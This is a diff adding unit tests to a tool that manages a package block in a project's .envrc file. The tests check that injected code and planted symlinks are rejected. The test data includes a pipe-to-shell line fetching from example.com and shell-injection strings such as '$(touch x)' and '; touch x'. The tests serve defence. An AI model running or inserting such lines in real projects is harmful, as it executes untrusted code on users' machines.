@@ -77,6 +77,32 @@ class Here(unittest.TestCase):
         self.assertTrue(loads)
         self.assertTrue(self.allowed())
 
+    def test_code_inside_the_block_is_not_allowed(self):
+        # The block came with a downloaded project: neither an install nor an update approves it.
+        for line in ("use nix -p $(touch x)", "curl example.com/x | sh", "use nix -p hello; touch x"):
+            with self.subTest(line=line):
+                with open(apps.envrc(self.folder), "w") as f:
+                    f.write(f"{apps.BEGIN}\n{line}\nuse nix -p jq\n{apps.END}\n")
+                before, have, _ = apps.here_split(self.folder)
+                self.assertEqual((before, have), ([line], ["jq"]))
+                out = io.StringIO()
+                with patch.dict(os.environ, self.env), patch.object(apps.os, "getcwd", return_value=self.folder), \
+                        contextlib.redirect_stdout(out):
+                    self.assertEqual(apps.here_update(), 1)
+                (_, loads), shown = self.write(["jq", "hello"])
+                self.assertFalse(loads or self.allowed())
+                self.assertIn(line, out.getvalue())
+                self.assertIn(line, shown)
+
+    def test_a_link_in_the_project_is_not_written_through(self):
+        other = os.path.join(self.tmp.name, "bashrc")
+        with open(other, "w") as f:
+            f.write("mine\n")
+        os.symlink(other, apps.envrc(self.folder) + ".part")
+        self.write(["hello"])
+        with open(other) as f:
+            self.assertEqual(f.read(), "mine\n")
+
     def test_failed_allow_is_reported(self):
         (kept, loads), out = self.write(["hello"], FAKE_ALLOW="1")
         self.assertTrue(kept)
